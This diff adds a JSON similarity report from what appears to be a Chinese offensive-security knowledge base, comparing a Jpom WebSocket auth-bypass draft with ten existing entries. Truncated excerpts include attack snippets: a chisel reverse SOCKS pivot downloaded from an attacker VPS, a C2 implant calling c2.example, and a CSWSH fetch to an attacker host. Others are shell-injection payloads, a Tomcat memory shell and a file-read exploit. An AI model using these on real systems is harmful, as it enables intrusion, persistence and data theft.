@@ -1,0 +1,321 @@
+{
+  "draft": {
+    "title": "Jpom WebSocket userId 条件表达式解析导致握手认证绕过",
+    "technique": "websocket-handshake-userid-condition-expression-auth-bypass",
+    "tags": [
+      "java",
+      "jpom",
+      "websocket",
+      "auth-bypass",
+      "authentication",
+      "hutool",
+      "condition-expression",
+      "cve-2026-120201"
+    ],
+    "aliases": [
+      "Jpom WebSocket 认证绕过",
+      "ServerWebSocketInterceptor userId 绕过",
+      "WebSocket 握手参数认证绕过",
+      "CVE-2026-120201 WebSocket 入口"
+    ]
+  },
+  "candidates": [
+    {
+      "id": "pentest-lateral-movement-chisel-reverse-socks-pivot",
+      "title": "Chisel 反向 SOCKS 隧道：单二进制 WebSocket 穿透只允许出站的内网",
+      "path": "pentest/lateral-movement",
+      "filename": "pentest-lateral-movement-chisel-reverse-socks-pivot.md",
+      "status": "verified",
+      "confidence": "high",
+      "excerpt": {
+        "conclusion": "已控内网主机只能出站时，把单个 chisel 二进制传上去，以 `chisel client VPS:7000 R:0.0.0.0:7001:socks` 反向连回攻击者 `chisel server -p 7000 -reverse`，攻击者即可在 VPS 的 7001 端口获得一个出口在内网主机的 SOCKS5 代理，用 Proxifier/proxychains 进入该内网继续横向。",
+        "principle": "- chisel 是单文件的 HTTP/WebSocket 隧道工具，客户端主动连服务端，因此天然适合穿过\"只允许内网出站、禁止入站\"的防火墙。 - `server -p 7000 -reverse` 在攻击机启动服务端并允许客户端注册反向端口转发；`client VPS:7000 R:0.0.0.0:7001:socks` 中的 `R:` 表示反向转发：由服务端监听 `0.0.0.0:7001`，把连到该端口的流量经 WebSocket 隧道送回客户端。 - 特殊目标名 `…",
+        "poc": "# 攻击者 VPS：启动反向服务端 ./chisel server -p 7000 -reverse # 已控内网主机：上传 chisel 后反连，VPS:7001 暴露 SOCKS5（出口在本机） wget http://VPS:8000/chisel && chmod +x chisel ./chisel client VPS:7000 R:0.0.0.0:7001:socks # 攻击机通过…"
+      },
+      "scores": {
+        "exact": false,
+        "trigram": 0.1186,
+        "title_trigram": 0.2188,
+        "body_containment": 0.0597,
+        "simhash_distance": 27,
+        "tag_overlap": 0.0714,
+        "cosine": null
+      },
+      "verdict": "new",
+      "action": "new"
+    },
+    {
+      "id": "pentest-c2-linux-websocket-json-implant-pty-shell",
+      "title": "手写 RFC6455 的 Linux C2 植入体：WebSocket + JSON 消息分发 + PTY 交互终端",
+      "path": "pentest/c2",
+      "filename": "pentest-c2-linux-websocket-json-implant-pty-shell.md",
+      "status": "verified",
+      "confidence": "high",
+      "excerpt": {
+        "conclusion": "Linux 植入体可以完全不依赖第三方 WebSocket 库，手工完成 HTTP Upgrade 握手与 RFC6455 掩码帧收发，通过 `/agent?token=<token>&id=<node>` 建立长连接，再用 JSON 消息 `hello`、`shell_open`、`shell_in`、`cmd_exec`、`fm_list` 驱动 PTY 交互终端、命令执行和文件浏览，形成实时双向控制通道。",
+        "principle": "- **握手**：向 C2 发起 `GET /agent?token=<TOKEN>&id=<NID> HTTP/1.1`，带 `Upgrade: websocket`、`Connection: Upgrade`、`Sec-WebSocket-Version: 13` 和随机 16 字节 base64 的 `Sec-WebSocket-Key`；服务端返回 `101 Switching Protocols` 即切换成功。样本客户端只检查状态行里是否有 `101`，没有校验 `…",
+        "poc": "import os, socket, base64, struct, json, ssl, pty, fcntl, select, threading C2, TOKEN, NID = 'http://c2.example', 'token', 'abcd1234' def ws_url(u): p = __import__('urllib.parse', fromlist=['urlparse'…"
+      },
+      "scores": {
+        "exact": false,
+        "trigram": 0.1045,
+        "title_trigram": 0.2188,
+        "body_containment": 0.063,
+        "simhash_distance": 31,
+        "tag_overlap": 0.0625,
+        "cosine": null
+      },
+      "verdict": "new",
+      "action": "new"
+    },
+    {
+      "id": "web-generic-csrf-samesite-strict-bypass-sibling-domain-cswsh",
+      "title": "SameSite=Strict 绕过：兄弟子域同站 + 跨站 WebSocket 劫持（CSWSH）窃取会话数据",
+      "path": "web/generic/csrf",
+      "filename": "web-generic-csrf-samesite-strict-bypass-sibling-domain-cswsh.md",
+      "status": "verified",
+      "confidence": "high",
+      "excerpt": {
+        "conclusion": "SameSite 以“站点”（scheme + 可注册域名 TLD+1）为单位而不是 origin；当攻击者能控制与目标同站点的兄弟子域（如 `attacker.example.com` 对 `app.example.com`）时，从兄弟域发起的请求会被浏览器视为同站并携带 `SameSite=Strict` Cookie；若目标 WebSocket 握手只依赖 Cookie、不校验 Origin/Token，即可实施跨站 WebSocket 劫持（CSWSH）读取聊天记录等…",
+        "principle": "- **site 与 origin 的差异**：`app.example.com` 与 `attacker.example.com` 是不同 origin，但同属 `example.com` 这个 site（scheme 也要一致）。SameSite 判定用的是 site，因此从兄弟子域发起的请求对目标而言是 same-site，Strict Cookie 仍会发送。 - **WebSocket 握手的 CSRF 本质**：`new WebSocket('wss://targ…",
+        "poc": "<script> var ws = new WebSocket('wss://victim.example/chat'); ws.onopen = function () { ws.send('READY'); }; ws.onmessage = function (event) { fetch('https://attacker-collaborator.example', { method: …"
+      },
+      "scores": {
+        "exact": false,
+        "trigram": 0.1014,
+        "title_trigram": 0.2188,
+        "body_containment": 0.0782,
+        "simhash_distance": 24,
+        "tag_overlap": 0.0714,
+        "cosine": null
+      },
+      "verdict": "new",
+      "action": "new"
+    },
+    {
+      "id": "ctf-web-ktor-websocket-dsl-sqli-h2-create-alias",
+      "title": "Ktor WebSocket 未授权订阅 + DSL SQL() 括号截断注入 H2，CREATE ALIAS 命令执行",
+      "path": "ctf/web",
+      "filename": "ctf-web-ktor-websocket-dsl-sqli-h2-create-alias.md",
+      "status": "verified",
+      "confidence": "high",
+      "excerpt": {
+        "conclusion": "知识图谱协作平台的 Ktor WebSocket 入口在收到空订阅请求时直接签发带 read/query/export/import 权限的会话；QUERY 的自定义 DSL 把 `SQL()` 内容直接交给 H2 执行，而解析器会裁掉末尾一个右括号——在包装右括号前加空格即可保留查询末尾引号，构造任意 SQL；随后用 H2 2.2.224 的 `CREATE ALIAS` 定义 Java 方法执行 `/bin/sh -c`，以应用用户身份读 flag。",
+        "principle": "- 入口是 `/ws/collab` 的 RFC6455 二进制 WebSocket。帧格式为魔数 `NXUS` + 1 字节 opcode + 大端 4 字节长度 + 载荷；opcode 对应 HELLO/AUTH/SUBSCRIBE/UPDATE/QUERY/EXPORT/IMPORT/RESULT。 - `SUBSCRIBE` 空请求即可获得带 `read/query/export/import` 权限的会话 token；并发时偶发订阅失败，重试即可，不需要利用竞态。 …",
+        "poc": "import os, struct, base64, socket, json HOST, PORT = \"target\", 19775 MAGIC = b\"NXUS\" OP = {\"HELLO\": 1, \"AUTH\": 2, \"SUBSCRIBE\": 3, \"UPDATE\": 4, \"QUERY\": 5, \"EXPORT\": 6, \"IMPORT\": 7, \"RESULT\": 8} def nx…"
+      },
+      "scores": {
+        "exact": false,
+        "trigram": 0.1,
+        "title_trigram": 0.2188,
+        "body_containment": 0.0662,
+        "simhash_distance": 18,
+        "tag_overlap": 0.0588,
+        "cosine": null
+      },
+      "verdict": "new",
+      "action": "new"
+    },
+    {
+      "id": "web-java-classloader-websocket-endpoint-memshell",
+      "title": "Tomcat JSR-356 WebSocket Endpoint 内存马：反射注册 WsServerContainer 端点实现持久命令通道",
+      "path": "web/java/classloader",
+      "filename": "web-java-classloader-websocket-endpoint-memshell.md",
+      "status": "verified",
+      "confidence": "high",
+      "excerpt": {
+        "conclusion": "在能执行一次任意 Java 代码的前提下，反射取得 Tomcat 的 `WsServerContainer` 并 `addEndpoint` 注册一个恶意 WebSocket Endpoint，即可获得不落文件、随应用存活到重启的全双工命令通道。",
+        "principle": "Tomcat 通过 JSR-356 的 `ServletContainerInitializer` 机制初始化 WebSocket：`WsSci.onStartup` 创建 `WsServerContainer`，并把它以属性名 `javax.websocket.server.ServerContainer`（Tomcat 10+ 为 `jakarta.websocket.server.ServerContainer`）放入 ServletContext 的 attribut…",
+        "poc": "import javax.websocket.*; import java.io.*; public class WsCmd extends Endpoint implements MessageHandler.Whole<String> { private Session s; @Override public void onOpen(Session s, EndpointConfig c) {…"
+      },
+      "scores": {
+        "exact": false,
+        "trigram": 0.0943,
+        "title_trigram": 0.25,
+        "body_containment": 0.0945,
+        "simhash_distance": 24,
+        "tag_overlap": 0.1538,
+        "cosine": null
+      },
+      "verdict": "new",
+      "action": "new"
+    },
+    {
+      "id": "web-generic-websocket-dokploy-container-terminal-command-injection",
+      "title": "Dokploy 容器终端 WebSocket 的 containerId/activeWay 直拼 shell：认证用户经 docker.sock 逃逸到宿主机（CVE-2026-24841）",
+      "path": "web/generic/websocket",
+      "filename": "web-generic-websocket-dokploy-container-terminal-command-injection.md",
+      "status": "verified",
+      "confidence": "high",
+      "excerpt": {
+        "conclusion": "Dokploy 0.26.6 之前的容器终端 WebSocket 端点 `/docker-container-terminal` 把查询参数 `containerId` 与 `activeWay` 原样拼进 shell 命令：SSH 分支为 `conn.exec(\"docker exec -it -w / <containerId> <activeWay>\", {pty:true})`，本地分支为 `spawn(shell, [\"-c\", \"docker exec -it -…",
+        "principle": "- 功能：Dokploy 的“容器终端”允许在 Web 面板里像 `docker exec -it ... /bin/sh` 一样进入容器；服务端入口是 WebSocket 端点 `/docker-container-terminal`，连接时解析 query 参数 `containerId`、`activeWay`，建立后把 WebSocket 数据流绑定到 `docker exec`。 - 缺陷：这两个参数没有做“应该长什么样”的校验或限制。`containerId` 本…",
+        "poc": "#!/usr/bin/env python3 # 依据公开 PoC 的最小复现（文章对其逐行分析） import sys, asyncio from urllib.parse import quote import websockets async def exploit(target, cookie, cmd): payload = f\"x;{cmd};#\" # 分号截断原 docker exe…"
+      },
+      "scores": {
+        "exact": false,
+        "trigram": 0.0918,
+        "title_trigram": 0.2812,
+        "body_containment": 0.0879,
+        "simhash_distance": 18,
+        "tag_overlap": 0.0714,
+        "cosine": null
+      },
+      "verdict": "new",
+      "action": "new"
+    },
+    {
+      "id": "web-generic-websocket-dokploy-container-logs-tail-since-injection",
+      "title": "Dokploy v0.26.6 修复遗漏 /docker-container-logs：tail/since 未校验导致 WebSocket 命令注入",
+      "path": "web/generic/websocket",
+      "filename": "web-generic-websocket-dokploy-container-logs-tail-since-injection.md",
+      "status": "verified",
+      "confidence": "high",
+      "excerpt": {
+        "conclusion": "Dokploy v0.26.6 只修复了 `/docker-container-terminal` 的命令注入，遗漏了 `/docker-container-logs`：该 WebSocket 端点把未校验的 `tail`、`since` 直接拼进 `docker container logs ...` 命令字符串并用 `spawn(shell, [\"-c\", command])` 执行；已登录用户把 `tail` 设为 `10; id; #` 即可截断原命令并执行任意 sh…",
+        "principle": "- `/docker-container-logs` 的 `on(\"connection\")` 从 URL 读取 `containerId`、`tail`、`search`、`since`、`serverId`、`runType`；只检查 `containerId` 是否为空和 `user/session` 是否存在，没有调用 `isValidContainerId()`。 - 命令构造为字符串拼接： `docker ${runType==='swarm'?'service'…",
+        "poc": "import asyncio from urllib.parse import quote import websockets async def exploit(target, cookie, tail_payload): uri = (f\"{target.replace('http','ws')}/docker-container-logs\" f\"?containerId=123&tail={…"
+      },
+      "scores": {
+        "exact": false,
+        "trigram": 0.091,
+        "title_trigram": 0.2188,
+        "body_containment": 0.0966,
+        "simhash_distance": 23,
+        "tag_overlap": 0.0667,
+        "cosine": null
+      },
+      "verdict": "new",
+      "action": "new"
+    },
+    {
+      "id": "web-generic-auth-1panel-mtls-cn-cert-forgery-rce",
+      "title": "1Panel Agent mTLS 只验 CN 不验签发者：自签名证书伪造 panel_client 打通终端 WebSocket RCE",
+      "path": "web/generic/auth",
+      "filename": "web-generic-auth-1panel-mtls-cn-cert-forgery-rce.md",
+      "status": "verified",
+      "confidence": "high",
+      "excerpt": {
+        "conclusion": "1Panel v2.0.5 的 agent 端 TLS 配置为 `tls.RequireAnyClientCert`：它要求客户端提供证书，但不校验证书是否由可信 CA 签发；应用层只检查证书 `Subject.CommonName == \"panel_client\"`。攻击者用任意自签名证书把 CN 设为 `panel_client` 即可通过全部校验，随后连接 `/api/v2/hosts/terminal` WebSocket，发送 `{\"type\":\"cmd\",\"da…",
+        "principle": "- Go `crypto/tls` 的 `ClientAuth` 有多个档位： - `NoClientCert`：不要求证书； - `RequestClientCert`：请求但不强制； - `RequireAnyClientCert`：**要求提供证书，但不验证证书链/签发者**； - `VerifyClientCertIfGiven`：提供了才验证； - `RequireAndVerifyClientCert`：要求并提供 CA 池进行验证。 `RequireAnyCli…",
+        "poc": "openssl req -x509 -newkey rsa:2048 -keyout panel_client.key -out panel_client.crt \\ -days 365 -nodes -subj \"/CN=panel_client\""
+      },
+      "scores": {
+        "exact": false,
+        "trigram": 0.0909,
+        "title_trigram": 0.2188,
+        "body_containment": 0.0814,
+        "simhash_distance": 29,
+        "tag_overlap": 0.1333,
+        "cosine": null
+      },
+      "verdict": "new",
+      "action": "new"
+    },
+    {
+      "id": "web-generic-websocket-vite-invoke-fetchmodule-file-read",
+      "title": "Vite 开发服务器 WebSocket 免 Origin 免 Token 调用 fetchModule 任意文件读取（CVE-2026-39363）",
+      "path": "web/generic/websocket",
+      "filename": "web-generic-websocket-vite-invoke-fetchmodule-file-read.md",
+      "status": "verified",
+      "confidence": "high",
+      "excerpt": {
+        "conclusion": "Vite 开发服务器的 WebSocket 在连接不带 `Origin` 头时不做 token 校验，攻击者可直接发送自定义 `vite:invoke` 事件调用 `fetchModule`，用 `file:///任意路径?raw`（或 `?inline`）让 `assetPlugin` 以 Vite 进程权限读取文件并作为 `export default \"...\"` 返回，完全绕过 `server.fs.allow` 的 HTTP 访问控制。",
+        "principle": "- Vite 的 HMR WebSocket 入口 `shouldHandle()` 按如下逻辑鉴权：请求带 `Origin` 头时检查 token；**不带 `Origin` 时直接返回 true**（源码注释称这是为了允许非浏览器客户端免 token 连接）。浏览器总会带 `Origin`，但任何非浏览器 WebSocket 客户端都可以省略它，因此形成认证绕过。 - WebSocket 建立后，`wss.on('connection')` 对每条消息做 JSON 解析：…",
+        "poc": "import json, websocket ws = websocket.create_connection(\"ws://target:5173/\", suppress_origin=True) ws.send(json.dumps({ \"type\": \"custom\", \"event\": \"vite:invoke\", \"data\": {\"name\": \"fetchModule\", \"id\": …"
+      },
+      "scores": {
+        "exact": false,
+        "trigram": 0.0862,
+        "title_trigram": 0.2188,
+        "body_containment": 0.0901,
+        "simhash_distance": 24,
+        "tag_overlap": 0.1333,
+        "cosine": null
+      },
+      "verdict": "new",
+      "action": "new"
+    },
+    {
+      "id": "defense-detection-websocket-memshell-arthas-remove",
+      "title": "Arthas 查杀 Tomcat WebSocket 内存马：枚举 WsServerContainer.configExactMatchMap 并移除恶意 Endpoint",
+      "path": "defense/detection",
+      "filename": "defense-detection-websocket-memshell-arthas-remove.md",
+      "status": "verified",
+      "confidence": "high",
+      "excerpt": {
+        "conclusion": "WebSocket 内存马通过 `ServerEndpointConfig.Builder.create(...).build()` 加 `WsServerContainer#addEndpoint` 动态注册恶意 Endpoint，路由与配置保存在 `configExactMatchMap`（`ConcurrentHashMap<path, ExactPathMatch>`）；用 Arthas `vmtool` 枚举该 map 的 key 和 `config.endpoin…",
+        "principle": "- **注入逻辑**：攻击者从 `ServletContext` 属性 `javax.websocket.server.ServerContainer` 取得 `WsServerContainer`，用 `ServerEndpointConfig.Builder.create(MyWebSocketEndpoint.class, \"/evil\").build()` 构造配置，再调用 `serverContainer.addEndpoint(config)` 动态注册。Tomc…",
+        "poc": "# 1) 枚举路由与 Endpoint 类名 vmtool --action getInstances --className org.apache.tomcat.websocket.server.WsServerContainer --express '#container=instances[0],#name=#container.configExactMatchMap.keySet().to…"
+      },
+      "scores": {
+        "exact": false,
+        "trigram": 0.0833,
+        "title_trigram": 0.25,
+        "body_containment": 0.0738,
+        "simhash_distance": 30,
+        "tag_overlap": 0.1538,
+        "cosine": null
+      },
+      "verdict": "new",
+      "action": "new"
+    }
+  ],
+  "recommendation": "new",
+  "embedding_error": null,
+  "summary": {
+    "duplicate": 0,
+    "likely_duplicate": 0,
+    "related": 0,
+    "new": 20
+  },
+  "draft_hash": "f9ccb8d7b8287497f87c13279eecb4b32dc05d998f00c897be102bf459a62ad6",
+  "path_check": {
+    "path": "web/generic/websocket",
+    "title": "Jpom WebSocket userId 条件表达式解析导致握手认证绕过",
+    "description": "",
+    "verdict": "exists",
+    "exact": {
+      "path": "web/generic/websocket",
+      "title": "WebSocket",
+      "description": "跨站 WebSocket 劫持、认证与消息注入。"
+    },
+    "candidates": [
+      {
+        "path": "web",
+        "title": "Web 安全",
+        "description": "Web 应用漏洞、框架/组件利用、协议与认证、注入与文件类问题。",
+        "score": 0.0294,
+        "verdict": "related"
+      },
+      {
+        "path": "web/java/expression",
+        "title": "表达式注入",
+        "description": "SpEL、OGNL、MVEL、EL 等表达式注入。",
+        "score": 0.0294,
+        "verdict": "related"
+      },
+      {
+        "path": "web/golang",
+        "title": "Go Web",
+        "description": "Go Web 框架、模板、反序列化与依赖漏洞。",
+        "score": 0.0294,
+        "verdict": "related"
+      },
+      {
+        "path": "tools/frida",
+        "title": "Frida",
+        "description": "Hook、插桩与自动化。",
+        "score": 0.0294,
+        "verdict": "related"
+      },
+      {
+        "path": "web/php",
+        "title": "PHP Web",
+        "description": "PHP 反序列化、文件包含、RCE 与框架漏洞。",
+        "score": 0.0286,
+        "verdict": "related"
+      }
+    ]
+  }
+}
